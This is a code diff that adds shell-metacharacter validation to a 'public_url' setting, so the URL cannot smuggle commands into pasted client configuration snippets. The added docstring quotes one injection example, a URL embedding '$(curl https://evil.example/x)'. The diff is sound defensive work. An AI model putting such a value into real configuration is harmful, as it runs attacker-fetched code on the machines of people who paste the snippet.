@@ -63,7 +63,7 @@ from .i18n import validate_locale
 from .logging_config import LEVEL_NAMES, apply_log_level, get_logger
 from .models import Setting
 from .net import parse_allowlist
-from .proxy.ssrf import notification_target_verdict
+from .proxy.ssrf import URL_SHELL_UNSAFE, notification_target_verdict
 from .security import KEY_ID_CHARS, KEY_PREFIX, unwrap_key
 
 # key -> (type, min, max). None bounds are unbounded. Only these keys are runtime-editable.
@@ -603,6 +603,17 @@ def validate_public_url(value: Any) -> str:
     Userinfo is refused for #325's reason: this value is exported in the config document and printed
     in every client snippet, so a password inside it would leak through both doors. `notify_url` got
     the same rule, and `logging_config.redact_url` (#274) exists to keep the same shape out of the log.
+
+    The shell-unsafe characters are refused for the same reason they are refused on a tunnel engine URL
+    (#951) and on a snippet's `base_url` (#952): this value is not only parsed, it is **printed as an
+    argument**. The Claude Code card writes `export ANTHROPIC_BASE_URL=<public_url>` with nothing around
+    it, so `https://router.example/$(curl https://evil.example/x)` is an assignment plus a command, and
+    the person who pastes it is whoever owns a key rather than the administrator who typed the setting.
+    #952 closed the printing door; this closes the write, so the value that reaches that card, the
+    config export and the Settings page is one that can be pasted (#1008). The set is
+    `proxy/ssrf.URL_SHELL_UNSAFE`, shared with those two doors so the three cannot drift, and it costs
+    nothing a real base address needs: scheme, host, port, path, trailing slash, IP literal and the
+    IPv6 bracket form all pass.
     """
     url = str(value or "").strip()
     if not url:
@@ -620,6 +631,13 @@ def validate_public_url(value: Any) -> str:
         raise ValueError(
             "must not carry userinfo (`user@host`): this address is exported in the config document "
             "and printed in the client snippets, so a credential inside it would leak through both"
+        )
+    unsafe = URL_SHELL_UNSAFE.search(url)
+    if unsafe is not None:
+        raise ValueError(
+            "public_url must not contain whitespace, quotes or shell metacharacters "
+            f"(found {unsafe.group()!r}): this address is printed as an argument in the client "
+            "configs and in the agent command, where an unquoted value is pasted into a shell"
         )
     return url
 
